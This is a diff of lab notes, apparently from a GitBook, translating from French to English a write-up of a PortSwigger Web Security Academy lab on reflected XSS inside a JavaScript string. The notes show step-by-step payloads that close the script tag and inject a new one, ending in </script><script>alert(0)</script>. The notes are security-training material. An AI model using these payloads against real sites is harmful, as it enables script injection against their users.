@@ -1,33 +1,52 @@
 ---
+description: >-
+  XSS in a JavaScript String with Apostrophe and Backslash Escaped notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# XSS in a JavaScript String with Apostrophe and Backslash Escaped
 
-# XSS dans une chaîne JavaScript avec apostrophe et antislash échappés
-
-### Reflected XSS into a JavaScript string with single quote and backslash escaped
+### Reflected XSS Into a JavaScript String with Single Quote and Backslash Escaped
 
 {% embed url="https://portswigger.net/web-security/cross-site-scripting/contexts/lab-javascript-string-single-quote-backslash-escaped" %}
 
-Reflected XSS dans la fonctionnalité de suivi des termes de recherche. La valeur reflétée est insérée dans une chaîne JavaScript ; les apostrophes simples et les backslashes sont échappés, ce qui complique l’évasion.
+Reflected XSS in the search terms tracking feature. The value reflected is inserted into a JavaScript string; Simple apostrophes and backslashes have escaped, making escape difficult.
 
-Objectif
+Objective
 
-* Réussir à sortir de la chaîne JavaScript échappée et appeler la fonction `alert()`.
+* Get out of the escaped JavaScript string and call `alert()`.
 
 <figure><img src="../../.gitbook/assets/{B4BF6BF3-E865-4CA6-93C3-77F303A56C58}.png" alt=""><figcaption></figcaption></figure>
 
 Observations actuelles
 
-* Si on envoie `testing`, la valeur est stockée dans la variable `searchTerm` du script.
-* Tentative d’introduire une nouvelle variable :\
-  `testing'; var=test='thisIsATest`\
-  → on observe que des guillemets et des antislashs () sont injectés/présents et empêchent l’injection directe.
+* If `testing` is sent, the value is stored in the `searchTerm` variable of the script.
+* Attempt to introduce a new variable:\
+`testing'; var=test='thisIsATest`\
+→ It is observed that quotation marks and antislashes () are injected/present and prevent direct injection.
 
 ```bash
 testing'; var=test='thisIsATest
 ```
 
-* En insérant simplement la balise de fermeture de script, on peut fermer le contexte script : `</script>`
+* Simply inserting the script closure tag can close the script context: `</script>`
 
 ```javascript
 </script>
@@ -35,7 +54,7 @@ testing'; var=test='thisIsATest
 
 <figure><img src="../../.gitbook/assets/{4896DDCD-7438-4CDB-8BCD-A2182B9B0377}.png" alt=""><figcaption></figcaption></figure>
 
-* Après fermeture, du texte HTML simple peut être rendu : `</script><h1>HACK</h1>`
+* After closing, simple HTML text can be rendered: `</script><h1>HACK</h1>`
 
 ```javascript
 </script><h1>HACK</h1>
@@ -43,7 +62,7 @@ testing'; var=test='thisIsATest
 
 <figure><img src="../../.gitbook/assets/{48AD1C5D-80B0-4D32-97C0-65A58F29B55B}.png" alt=""><figcaption></figcaption></figure>
 
-* Et enfin, il est possible d’exécuter un `alert` en ajoutant un nouveau `<script>` après la fermeture : `</script><script>alert(0)</script>`
+* And finally, it is possible to run a `alert` by adding a new `<script>` after closing: `</script><script>alert(0)</script>`
 
 ```javascript
 </script><script>alert(0)</script>
